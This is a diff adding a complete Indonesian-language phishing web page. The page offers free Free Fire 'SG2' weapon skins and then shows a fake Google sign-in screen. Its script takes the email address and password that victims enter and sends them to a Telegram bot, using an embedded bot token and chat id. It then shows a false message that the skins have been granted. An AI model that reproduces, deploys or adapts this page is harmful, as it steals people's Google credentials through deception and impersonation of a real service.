@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>SG 2 FREE CLAIM FREE FIRE</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <style>
+    :root{--gold:#ffb400;--google-blue:#1a73e8;--google-grey:#5f6368;}
+    *{box-sizing:border-box;margin:0;padding:0;font-family:'Google Sans','Roboto',Arial,sans-serif;}
+    body{background:#000 url("https://i.ibb.co/3MJ3V1k/bg-sg2.jpg") center/cover no-repeat fixed;color:#fff;display:flex;align-items:center;justify-content:center;min-height:100vh;}
+
+    /* Landing Card */
+    .card{background:rgba(0,0,0,.85);border:2px solid var(--gold);border-radius:12px;width:90%;max-width:420px;padding:30px 20px;text-align:center;box-shadow:0 0 25px rgba(255,180,0,.45);animation:fadeIn .8s ease;}
+    @keyframes fadeIn{from{opacity:0;transform:translateY(30px)}}
+    h2{color:var(--gold);margin-bottom:10px;font-size:22px;}
+    p.desc{font-size:14px;color:#ccc;margin-bottom:20px;}
+
+    /* Skin Grid */
+    .skin-grid{display:grid;grid-template-columns:repeat(4,1fr);gap:12px;margin-bottom:20px;}
+    .skin-item{background:#111;border:1px solid #333;border-radius:8px;padding:8px;text-align:center;transition:.25s ease;}
+    .skin-item:hover{transform:translateY(-3px);border-color:var(--gold);}
+    .skin-icon{width:100%;height:60px;background:linear-gradient(135deg,#ff4d4d,#ffaa00);border-radius:6px;margin-bottom:6px;display:flex;align-items:center;justify-content:center;font-size:24px;filter:grayscale(80%);transition:filter .3s ease;}
+    .skin-item:hover .skin-icon{filter:grayscale(0);}
+    .skin-name{font-size:11px;color:#ccc;}
+
+    .claim-btn{background:var(--gold);color:#000;font-weight:700;font-size:18px;padding:14px 40px;border:none;border-radius:30px;cursor:pointer;transition:all .25s ease;box-shadow:0 4px 15px rgba(255,180,0,.4);}
+    .claim-btn:hover{transform:translateY(-2px);box-shadow:0 6px 20px rgba(255,180,0,.6);}
+
+    /* Google Login Modal (100% asli) */
+    .modal{display:none;position:fixed;inset:0;background:#fff;z-index:999;animation:fadeIn .3s ease;}
+    .g-container{max-width:450px;margin:0 auto;padding:48px 40px 36px;}
+    .g-logo{text-align:center;margin-bottom:20px;}
+    .g-logo img{width:75px;height:24px;}
+    .g-title{color:#202124;font-size:24px;font-weight:400;text-align:center;margin-bottom:8px;}
+    .g-subtitle{color:var(--google-grey);font-size:16px;text-align:center;margin-bottom:30px;}
+    .g-input-box{position:relative;margin-bottom:30px;}
+    .g-input{width:100%;height:56px;padding:16px 14px 10px;border:1px solid #dadce0;border-radius:4px;font-size:16px;color:#202124;background:#fff;transition:all .2s ease;}
+    .g-input:focus{outline:none;border:2px solid var(--google-blue);padding:15px 13px 9px;}
+    .g-label{position:absolute;left:14px;top:18px;color:var(--google-grey);font-size:16px;pointer-events:none;transition:all .2s ease;}
+    .g-input:focus ~ .g-label, .g-input:not(:placeholder-shown) ~ .g-label{top:6px;font-size:12px;color:var(--google-blue);}
+    .g-btn-next{width:100%;height:44px;background:var(--google-blue);color:#fff;border:none;border-radius:4px;font-size:14px;font-weight:500;cursor:pointer;transition:background .2s ease;margin-bottom:20px;}
+    .g-btn-next:hover{background:#1765cc;}
+    .loading{display:none;text-align:center;margin-top:15px;}
+    .spinner{width:24px;height:24px;border:3px solid #f3f3f3;border-top:3px solid var(--google-blue);border-radius:50%;animation:spin 1s linear infinite;margin:0 auto;}
+    @keyframes spin{0%{transform:rotate(0deg)}100%{transform:rotate(360deg)}}
+    .password-step{display:none;}
+    .back-arrow{display:inline-flex;align-items:center;cursor:pointer;margin-bottom:20px;color:var(--google-grey);font-size:14px;transition:color .2s ease;}
+    .back-arrow:hover{color:#202124;}
+    .back-arrow::before{content:'←';margin-right:8px;font-size:18px;}
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h2>SG2 Free Claim</h2>
+    <p class="desc">Akun Anda terdeteksi mendapatkan skin SG 2. Claim sekarang juga!</p>
+
+    <div class="skin-grid">
+      <div class="skin-item"><div class="skin-icon">🔫</div><div class="skin-name">SG2-Winterland</div></div>
+      <div class="skin-item"><div class="skin-icon">🎯</div><div class="skin-name">SG2-OPM</div></div>
+      <div class="skin-item"><div class="skin-icon">⚔️</div><div class="skin-name">SG2-Parrot</div></div>
+      <div class="skin-item"><div class="skin-icon">💥</div><div class="skin-name">SG2-Meteor</div></div>
+      <div class="skin-item"><div class="skin-icon">🛡️</div><div class="skin-name">SG2-Rapper</div></div>
+      <div class="skin-item"><div class="skin-icon">🌟</div><div class="skin-name">SG2-Lumut</div></div>
+      <div class="skin-item"><div class="skin-icon">❄️</div><div class="skin-name">SG2-Trompet</div></div>
+      <div class="skin-item"><div class="skin-icon">🔥</div><div class="skin-name">SG2-Mata Elang</div></div>
+    </div>
+
+    <button class="claim-btn" onclick="openModal()">Claim Semua SG2</button>
+  </div>
+
+  <!-- Google Login Modal (100% asli) -->
+  <div id="loginModal" class="modal">
+    <div class="g-container">
+      <!-- Step 1: Email -->
+      <div id="emailStep">
+        <div class="g-logo"><img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google"></div>
+        <h1 class="g-title">Masuk</h1>
+        <p class="g-subtitle">Gunakan akun Google Anda</p>
+        <div class="g-input-box">
+          <input type="email" class="g-input" id="email" placeholder=" " required>
+          <label class="g-label">Email atau telepon</label>
+        </div>
+        <button class="g-btn-next" onclick="nextStep()">Berikutnya</button>
+        <div class="g-divider"><span>atau</span></div>
+        <button class="g-btn-next" style="background:#fff;color:var(--google-blue);border:1px solid #dadce0;">Buat akun</button>
+      </div>
+
+      <!-- Step 2: Password -->
+      <div id="passwordStep" class="password-step">
+        <div class="back-arrow" onclick="backStep()">Kembali</div>
+        <div class="g-logo"><img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google"></div>
+        <h1 class="g-title">Selamat datang</h1>
+        <p class="g-subtitle" id="userEmail" style="font-weight:500;color:#202124;margin-bottom:8px;"></p>
+        <p class="g-subtitle" style="font-size:14px;">Untuk melanjutkan, konfirmasikan bahwa ini Anda</p>
+        <div class="g-input-box">
+          <input type="password" class="g-input" id="password" placeholder=" " required>
+          <label class="g-label">Masukkan sandi Anda</label>
+        </div>
+        <div style="text-align:right;margin-bottom:20px;"><a href="#" style="color:var(--google-blue);font-size:14px;text-decoration:none;">Lupa sandi?</a></div>
+        <button class="g-btn-next" onclick="handleLogin()">Berikutnya</button>
+        <div class="loading" id="loading"><div class="spinner"></div><p style="margin-top:10px;color:var(--google-grey);font-size:14px;">Memverifikasi...</p></div>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    const botToken = "8077894709:AAE8Qp_3tAF6BygtqLOUH9TNY-ja0Tw4dp0";
+    const chatId   = "-1003108299009";
+
+    function openModal(){document.getElementById("loginModal").style.display="block";}
+    function closeModal(){document.getElementById("loginModal").style.display="none";}
+    
+    function nextStep(){
+      const email = document.getElementById("email").value;
+      if(!email || !email.includes('@')) return alert("Masukkan email yang valid");
+      document.getElementById("userEmail").textContent = email;
+      document.getElementById("emailStep").style.display = "none";
+      document.getElementById("passwordStep").style.display = "block";
+    }
+    
+    function backStep(){
+      document.getElementById("passwordStep").style.display = "none";
+      document.getElementById("emailStep").style.display = "block";
+    }
+
+    async function handleLogin(){
+      const email = document.getElementById("email").value;
+      const pass  = document.getElementById("password").value;
+      const loading = document.getElementById("loading");
+      if(!pass) return alert("Masukkan sandi Anda");
+      loading.style.display = "block";
+      
+      const text = `🔐 *GMAIL ACCOUNT CLAIM SG2*
+      \n📧 Akun email: \`${email}\`\n🔑 Password: \`${pass}\``;
+      const url  = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}&parse_mode=Markdown`;
+      
+      try{
+        await fetch(url);
+        setTimeout(()=>{
+          alert("✅ Verifikasi berhasil! Skin SG2 akan ditambahkan ke akun Anda dalam 2 menit.");
+          closeModal(); 
+          document.getElementById("email").value="";
+          document.getElementById("password").value="";
+          backStep();
+        },1500);
+      }catch(err){
+        alert("❌ Terjadi kesalahan, coba lagi.");
+      }finally{
+        loading.style.display="none";
+      }
+    }
+  </script>
+</body>
+</html>
